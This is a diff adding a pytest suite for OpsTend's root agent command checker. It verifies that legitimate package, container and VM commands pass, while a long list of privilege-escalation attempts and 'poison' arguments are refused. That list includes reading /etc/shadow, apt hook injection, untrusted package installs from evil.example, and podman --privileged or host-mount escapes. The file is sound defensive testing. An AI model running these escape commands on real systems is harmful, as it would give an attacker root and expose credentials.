@@ -1,0 +1,423 @@
+"""The root agent's rules: OpsTend's own commands pass; every known way from the service
+user to root is refused; random variations of both never open one.
+"""
+
+import random
+
+import pytest
+
+from opstend.adapters.runner import ALLOWED
+from opstend.agent import check
+from opstend.workloads.plan import OPSTEND
+
+# What the agent ran in the lab (from its journal), and what the code builds.
+OWN = [
+    ["apt-get", "-q", "-o", "APT::Update::Error-Mode=any", "update"],
+    ["apt-get", "-y", "-q", "-o", "Dpkg::Options::=--force-confold", "upgrade"],
+    ["apt-get", "-y", "-q", "install", "--only-upgrade", "openssl", "libssl3t64"],
+    ["apt-get", "-s", "-q", "upgrade"],
+    ["dnf", "-q", "--refresh", "makecache"],
+    ["dnf", "-y", "-q", "upgrade", "--security"],
+    ["zypper", "-n", "-q", "patch", "--category", "security"],
+    ["zypper", "-n", "-q", "refresh"],
+    ["apk", "update", "-q"],
+    ["apk", "upgrade", "-q"],
+    ["apk", "info", "-v"],
+    ["pacman", "-Syu", "--noconfirm"],
+    ["pacman", "-Q"],
+    ["rpm", "-qa", "--qf", "%{NAME}\t%{EPOCHNUM}:%{VERSION}-%{RELEASE}\t%{ARCH}\n"],
+    ["dpkg-query", "-W", "-f", "${Package}\t${Version}\t${Architecture}\n"],
+    ["cat", "/etc/os-release"],
+    ["cat", "/proc/meminfo"],
+    ["cat", "/proc/1/comm"],
+    ["cat", "/proc/loadavg"],
+    ["cat", "/proc/sys/kernel/random/boot_id"],
+    ["cat", "/var/run/reboot-required"],
+    ["cat", "/sys/class/net/eth0/speed"],
+    ["ip", "-j", "addr"],
+    ["ip", "-j", "-d", "link", "show"],
+    ["ip", "-j", "route"],
+    ["nft", "list", "ruleset"],
+    ["systemctl", "is-enabled", "unattended-upgrades.service"],
+    ["systemctl", "--no-block", "reboot"],
+    *([["reboot"]] if "reboot" in ALLOWED else []),  # OpenRC
+    ["systemctl", "restart", "opstend.service"],
+    ["udevadm", "info", "--export-db"],
+    ["sshd", "-T"],
+    ["ss", "-Htlnp"],
+    ["uname", "-n", "-m"],
+    ["nproc"],
+    ["virsh", "--version"],
+    ["virsh", "list", "--all"],
+    ["virsh", "snapshot-create-as", "dev", "pre", "--description", "OpsTend snapshot", "--atomic"],
+    [
+        "virsh",
+        "migrate",
+        "--live",
+        "--persistent",
+        "--undefinesource",
+        "dev",
+        "qemu+ssh://b/system",
+    ],
+    ["virt-clone", "--original", "tpl", "--name", "copy", "--auto-clone"],
+    [
+        "restic",
+        "-r",
+        "/srv/backup",
+        "backup",
+        "--tag",
+        "opstend-guest=x",
+        "--json",
+        "/var/lib/containers/storage/volumes/opstend-kuma-data/_data",
+    ],
+    ["trivy", "rootfs", "--quiet", "--scanners", "vuln", "--format", "json", "/"],
+    ["wg", "show", "opstend0", "dump"],
+    ["podman", "--version"],
+    ["podman", "ps", "-a", "--format", "json"],
+    ["podman", "start", "kuma-app"],
+    ["podman", "stop", "--time", "30", "kuma-app"],
+    ["podman", "restart", "whoami-web"],
+    ["podman", "rm", "-f", "whoami-web"],
+    ["podman", "logs", "--tail", "200", "kuma-app"],
+    ["podman", "inspect", "--format", "{{json .Mounts}}", "kuma-app"],
+    ["podman", "image", "inspect", "docker.io/library/postgres:17"],
+    ["podman", "pull", "--quiet", "docker.io/louislam/uptime-kuma@sha256:" + "a" * 64],
+    ["podman", "network", "create", "--label", "opstend.workload=kuma", "--internal", "n"],
+    ["podman", "network", "connect", "--alias", "db", "net", "kuma-app"],
+    ["podman", "volume", "create", "--label", "opstend.workload=kuma", "opstend-kuma-data"],
+    ["podman", "volume", "exists", "opstend-kuma-data"],
+    ["podman", "volume", "rm", "-f", "opstend-kuma-data"],
+    ["podman", "secret", "create", "--replace", "opstend-kuma-key", "-"],
+    ["podman", "secret", "rm", "opstend-kuma-key"],
+    ["podman", "container", "clone", "tpl", "copy"],
+    ["podman", "healthcheck", "run", "kuma-app"],
+    [
+        "podman",
+        "run",
+        "--detach",
+        "--replace",
+        "--name",
+        "kuma-app",
+        "--label",
+        "opstend.workload=kuma",
+        "--network",
+        "kuma:alias=app",
+        "--cap-drop=ALL",
+        "--cap-add=CHOWN,SETUID,SETGID,FOWNER,DAC_OVERRIDE",
+        "--sysctl=net.ipv4.ip_unprivileged_port_start=0",
+        "--security-opt=no-new-privileges",
+        "--userns=auto",
+        "--cpus=1.0",
+        "--memory=512m",
+        "--pids-limit=1024",
+        "--restart=always",
+        "--log-opt",
+        "max-size=10m",
+        "--read-only",
+        "--tmpfs=/tmp:rw,size=64m",
+        "--volume",
+        "opstend-kuma-data:/app/data:Z",
+        "--secret",
+        "opstend-kuma-key,type=env,target=KEY",
+        "--env",
+        "TZ=UTC",
+        "--device",
+        "/dev/ttyUSB0:/dev/ttyUSB0:rwm",
+        "--device",
+        "nvidia.com/gpu=all",
+        "--publish",
+        "10.0.0.2:3001:3001",
+        "docker.io/louislam/uptime-kuma:2",
+        "node",
+        "-v",
+    ],
+    [
+        "podman",
+        "run",
+        "--rm",
+        "--pull=missing",
+        "-v",
+        "opstend-trivy-cache:/root/.cache",
+        "docker.io/aquasec/trivy:0.76.2",
+        "image",
+        "--quiet",
+        "--format",
+        "json",
+        "x/y:1",
+    ],
+    [
+        "podman",
+        "run",
+        "--rm",
+        "--userns=container:kuma-app",
+        "--volumes-from",
+        "kuma-app",
+        "--network",
+        "none",
+        "docker.io/library/busybox",
+        "tar",
+        "-C",
+        "/",
+        "-cf",
+        "-",
+        "data",
+    ],
+    ["podman", "create", "--replace", "--name", "vfy-1-app", "--network", "vfy-1", "img:1"],
+    [OPSTEND, "isolate"],
+    [OPSTEND, "self-update", "--version", "1.0.0"],
+    ["opstend", "vpn-apply"],
+]
+
+ESCAPES = [
+    # a program given by a path the service user could have written
+    ["/tmp/x/podman", "ps"],
+    ["./podman", "ps"],
+    ["/home/opstend/apt-get", "update"],
+    # reading anything
+    ["cat", "/etc/shadow"],
+    ["cat", "/proc/../etc/shadow"],
+    ["cat", "/proc/self/root/etc/shadow"],
+    ["cat", "/proc/1/environ"],
+    ["cat", "/sys/class/net/../../../etc/shadow"],
+    ["cat", "/sys/class/net/eth0/../../../../etc/shadow"],
+    ["cat"],
+    # package managers that run scripts or take files
+    ["apt-get", "-o", "APT::Update::Pre-Invoke::=sh -c id", "update"],
+    ["apt-get", "-oAPT::Update::Pre-Invoke::=id", "update"],
+    ["apt-get", "--option=Dpkg::Pre-Invoke::=id", "upgrade"],
+    ["apt-get", "-c", "/tmp/apt.conf", "update"],
+    ["apt-get", "install", "./evil.deb"],
+    ["apt-get", "install", "/tmp/evil.deb"],
+    ["apt-get", "purge", "openssh-server"],
+    ["dnf", "install", "/tmp/evil.rpm"],
+    ["dnf", "install", "https://evil.example/x.rpm"],
+    ["dnf", "--setopt=install_weak_deps=0", "install", "x"],
+    ["dnf", "--repofrompath=e,https://evil.example", "install", "x"],
+    ["dnf", "--nogpgcheck", "install", "x"],
+    ["dnf", "-c", "/tmp/dnf.conf", "upgrade"],
+    ["dnf", "shell"],
+    ["dnf", "config-manager", "--add-repo", "https://evil.example/r.repo"],
+    ["zypper", "-n", "install", "/tmp/evil.rpm"],
+    ["zypper", "--plus-repo", "https://evil.example", "in", "x"],
+    ["zypper", "--no-gpg-checks", "in", "x"],
+    ["zypper", "ar", "https://evil.example", "e"],
+    ["apk", "add", "--allow-untrusted", "/tmp/evil.apk"],
+    ["apk", "add", "-X", "https://evil.example", "x"],
+    ["apk", "del", "openssh"],
+    ["pacman", "-U", "/tmp/evil.pkg.tar.zst"],
+    ["pacman", "-Udd", "https://evil.example/x"],
+    ["pacman", "--hookdir", "/tmp/h", "-Syu"],
+    ["pacman", "-Rns", "openssh"],
+    ["rpm", "-i", "/tmp/evil.rpm"],
+    ["rpm", "-Uvh", "/tmp/evil.rpm"],
+    ["rpm", "--eval", "%(id)"],
+    ["rpm", "-q", "--pipe", "sh", "bash"],
+    ["rpm", "-qa", "--qf", "%(id)"],
+    # services
+    ["systemctl", "link", "/tmp/evil.service"],
+    ["systemctl", "enable", "/tmp/evil.service"],
+    ["systemctl", "start", "/tmp/evil.service"],
+    ["systemctl", "edit", "ssh"],
+    ["systemctl", "set-environment", "LD_PRELOAD=/tmp/x.so"],
+    ["systemctl", "import-environment"],
+    ["systemctl", "set-property", "ssh", "CPUQuota=1%"],
+    ["systemctl", "--root=/tmp/r", "enable", "x"],
+    ["rc-update", "add", "/tmp/evil"],
+    ["rc-service", "/tmp/evil", "start"],
+    ["journalctl", "--vacuum-time=1s"],
+    ["journalctl", "--vacuum-size=1"],
+    ["journalctl", "--rotate"],
+    # network
+    ["ip", "netns", "exec", "x", "sh"],
+    ["ip", "-b", "/tmp/cmds"],
+    ["ip", "-n", "x", "link"],
+    ["nft", "flush", "ruleset"],
+    ["nft", "-f", "/tmp/rules"],
+    ["wg", "setconf", "wg0", "/etc/shadow"],
+    ["wg", "set", "wg0", "private-key", "/etc/shadow"],
+    ["ethtool", "-E", "eth0", "magic", "0", "offset", "0", "value", "0"],
+    ["ethtool", "-f", "eth0", "/tmp/fw"],
+    ["udevadm", "trigger"],
+    ["reboot", "-f"],
+    ["reboot", "--no-wall", "now"],
+    ["sshd", "-f", "/tmp/sshd_config"],
+    # virtual machines
+    ["virsh", "define", "/tmp/evil.xml"],
+    ["virsh", "-c", "qemu+ext:///system?command=/tmp/x", "list"],
+    ["virsh", "migrate", "dev", "qemu+ext:///system?command=/tmp/x"],
+    ["virsh", "qemu-monitor-command", "dev", "x"],
+    ["virt-clone", "--original", "x", "--file", "/etc/shadow"],
+    ["qm", "guest", "exec", "100", "sh"],
+    ["pct", "exec", "100", "sh"],
+    ["pct", "push", "100", "/etc/shadow", "/tmp/s"],
+    ["pvesh", "create", "/nodes/x/execute"],
+    # backups and scans
+    ["restic", "-r", "/tmp/r", "--password-command", "sh -c id", "snapshots"],
+    ["restic", "-r", "/tmp/r", "--insecure-no-password", "backup", "/etc/shadow"],
+    ["restic", "-r", "/tmp/r", "init"],
+    ["restic", "-r", "/srv/backup", "backup", "/etc/shadow"],
+    [
+        "restic",
+        "-r",
+        "/srv/backup",
+        "backup",
+        "/var/lib/containers/storage/volumes/../../../../etc",
+    ],
+    ["restic", "-r", "/tmp/r", "dump", "latest", "/etc/shadow"],
+    ["restic", "-r", "/tmp/r", "restore", "latest", "--target", "/etc"],
+    ["restic", "self-update", "--output", "/usr/bin/restic"],
+    ["restic", "-o", "sftp.command=sh -c id", "-r", "sftp:x:/r", "snapshots"],
+    ["trivy", "rootfs", "--output", "/etc/cron.d/x", "/"],
+    ["trivy", "plugin", "install", "https://evil.example/p"],
+    ["trivy", "rootfs", "--config", "/tmp/t.yaml", "/"],
+    ["env", "bash"],
+    ["bash", "-c", "id"],
+    ["sh", "-c", "id"],
+    ["python3", "-c", "import os"],
+    # containers
+    ["podman", "exec", "x", "sh"],
+    ["podman", "container", "exec", "x", "sh"],
+    ["podman", "--runtime", "/tmp/x", "ps"],
+    ["podman", "--runtime=/tmp/x", "run", "img"],
+    ["podman", "ps", "--runtime=/tmp/x"],
+    ["podman", "--conmon", "/tmp/x", "start", "c"],
+    ["podman", "--hooks-dir", "/tmp/h", "start", "c"],
+    ["podman", "--module", "/tmp/m.conf", "start", "c"],
+    ["podman", "--root", "/tmp/r", "ps"],
+    ["podman", "start", "--runtime", "/tmp/x", "c"],
+    ["podman", "run", "--privileged", "img"],
+    ["podman", "run", "--privileged=true", "img"],
+    ["podman", "run", "-v", "/:/host", "img"],
+    ["podman", "run", "--volume=/etc:/e", "img"],
+    ["podman", "run", "-v", "./x:/x", "img"],
+    ["podman", "run", "--mount", "type=bind,src=/,dst=/h", "img"],
+    ["podman", "run", "--mount=type=volume,src=/etc,dst=/h", "img"],
+    ["podman", "run", "--pid=host", "img"],
+    ["podman", "run", "--network=host", "img"],
+    ["podman", "run", "--net", "host", "img"],
+    ["podman", "run", "--network", "ns:/proc/1/ns/net", "img"],
+    ["podman", "run", "--ipc=host", "img"],
+    ["podman", "run", "--uts=host", "img"],
+    ["podman", "run", "--userns=host", "img"],
+    ["podman", "run", "--userns", "keep-id", "img"],
+    ["podman", "run", "--uidmap", "0:0:1", "img"],
+    ["podman", "run", "--cap-add=SYS_ADMIN", "img"],
+    ["podman", "run", "--cap-add", "all", "img"],
+    ["podman", "run", "--cap-add=CHOWN,CAP_SYS_PTRACE", "img"],
+    ["podman", "run", "--security-opt", "seccomp=unconfined", "img"],
+    ["podman", "run", "--security-opt=label=disable", "img"],
+    ["podman", "run", "--security-opt", "apparmor=unconfined", "img"],
+    ["podman", "run", "--device", "/dev/sda", "img"],
+    ["podman", "run", "--device=/dev/nvme0n1:/d", "img"],
+    ["podman", "run", "--device", "/dev/mem", "img"],
+    ["podman", "run", "--device", "/dev/../dev/sda", "img"],
+    ["podman", "run", "--device", "/etc/shadow", "img"],
+    ["podman", "run", "--device-cgroup-rule", "b *:* rwm", "img"],
+    ["podman", "run", "--rootfs", "/", "sh"],
+    ["podman", "run", "--pidfile", "/etc/cron.d/x", "img"],
+    ["podman", "run", "--cidfile", "/etc/cron.d/x", "img"],
+    ["podman", "run", "--conmon-pidfile", "/etc/x", "img"],
+    ["podman", "run", "--env-file", "/etc/shadow", "img"],
+    ["podman", "run", "--label-file", "/etc/shadow", "img"],
+    ["podman", "run", "--log-opt", "path=/etc/cron.d/x", "img"],
+    ["podman", "run", "--log-driver", "syslog", "img"],
+    ["podman", "run", "--init-path", "/tmp/x", "img"],
+    ["podman", "run", "--hooks-dir", "/tmp/h", "img"],
+    ["podman", "run", "--annotation", "run.oci.hooks=x", "img"],
+    ["podman", "run", "--env-host", "img"],
+    ["podman", "run", "--preserve-fds", "5", "img"],
+    ["podman", "run", "--authfile", "/etc/shadow", "img"],
+    ["podman", "run", "--name"],
+    ["podman", "run"],
+    ["podman", "create", "-v", "/:/h", "img"],
+    ["podman", "container", "clone", "--volume", "/:/h", "tpl", "copy"],
+    ["podman", "secret", "create", "s", "/etc/shadow"],
+    ["podman", "secret", "create", "--driver", "shell", "--driver-opts", "store=id", "s", "-"],
+    ["podman", "volume", "create", "--opt", "device=/", "--opt", "o=bind", "v"],
+    ["podman", "volume", "create", "-o", "type=none", "v"],
+    ["podman", "volume", "create", "--driver", "local", "v"],
+    ["podman", "cp", "/etc/shadow", "c:/s"],
+    ["podman", "mount", "c"],
+    ["podman", "unshare", "sh"],
+    ["podman", "save", "-o", "/etc/cron.d/x", "img"],
+    ["podman", "image", "save", "-o", "/etc/x", "img"],
+    ["podman", "export", "-o", "/etc/x", "c"],
+    ["podman", "load", "-i", "/tmp/x.tar"],
+    ["podman", "build", "/tmp/ctx"],
+    ["podman", "play", "kube", "/tmp/pod.yaml"],
+    ["podman", "kube", "play", "/tmp/pod.yaml"],
+    ["podman", "system", "reset"],
+    ["podman", "machine", "init"],
+    ["podman", "generate", "systemd", "--files", "c"],
+    ["podman", "commit", "c", "img"],
+    ["podman", "pull", "--authfile", "/etc/shadow", "img"],
+    ["docker", "run", "-v", "/:/h", "img"],
+    ["docker", "-H", "tcp://evil.example", "ps"],
+]
+
+
+@pytest.mark.parametrize("argv", OWN, ids=lambda a: " ".join(a)[:60])
+def test_opstends_own_commands_pass(argv):
+    check(argv)
+
+
+@pytest.mark.parametrize("argv", ESCAPES, ids=lambda a: " ".join(a)[:60])
+def test_every_known_way_to_root_is_refused(argv):
+    with pytest.raises(PermissionError):
+        check(argv)
+
+
+# Tokens that, wherever podman, a package manager or another program reads them as
+# its own, would open a way out.
+POISON = [
+    "--privileged", "--privileged=true", "--pid=host", "--network=host", "--userns=host",
+    "--cap-add=SYS_ADMIN", "--security-opt=seccomp=unconfined", "--rootfs=/",
+    "--volume=/:/host", "--mount=type=bind,src=/,dst=/h", "--device=/dev/sda",
+    "--env-file=/etc/shadow", "--pidfile=/etc/x", "--runtime=/tmp/x", "--conmon=/tmp/x",
+    "--hooks-dir=/tmp/h", "--root=/tmp/r", "--log-opt=path=/etc/x",
+    "--option=APT::Update::Pre-Invoke::=id", "--setopt=x=y", "--repofrompath=e,/tmp",
+    "--nogpgcheck", "--allow-untrusted", "--plus-repo=/tmp", "--hookdir=/tmp/h",
+    "--password-command=id", "--insecure-no-password", "--output=/etc/x", "--config=/tmp/c",
+    "/tmp/evil.deb", "/etc/shadow", "../../etc/shadow", "https://evil.example/x",
+]  # fmt: skip
+
+
+OPTIONS = [p for p in POISON if p.startswith("-")]
+
+
+def poisoned(rng: random.Random, argv: list[str]) -> list[str]:
+    """One poisonous token, somewhere a program reads options: never after a podman
+    image (that belongs to the container), never as the value of the option before it.
+    """
+    args = argv[1:]
+    if argv[0] == "podman" and args[:1] in (["run"], ["create"]):
+        spots = [0, 1]  # before the command, and first among its options
+    else:
+        spots = [i for i in range(len(args) + 1) if i == 0 or "=" in args[i - 1]
+                 or not args[i - 1].startswith("-") or args[i - 1] in ("-q", "-y", "-n")]  # fmt: skip
+    at = rng.choice(spots)
+    # Among podman's options, a word that is not an option takes the image's place.
+    pool = OPTIONS if spots == [0, 1] else POISON
+    return [argv[0], *args[:at], rng.choice(pool), *args[at:]]
+
+
+def test_no_random_variation_of_a_command_opens_a_way_out():
+    rng = random.Random(20261201)
+    commands = [c for c in OWN if c[0] not in ("cat", "nproc", "uname", "opstend", OPSTEND)]
+    let_through = []
+    for _ in range(20_000):
+        argv = poisoned(rng, rng.choice(commands))
+        try:
+            check(argv)
+        except PermissionError:
+            continue
+        let_through.append(argv)
+    # Harmless where a program ignores what it does not know is not good enough: none.
+    assert not let_through, let_through[:10]
+
+
+def test_every_program_on_the_allowlist_has_a_rule():
+    from opstend.agent_rules import REFUSED, RULES
+
+    # `opstend` itself is checked by the agent: fixed subcommands only.
+    assert ALLOWED - {"opstend"} <= set(RULES) | REFUSED
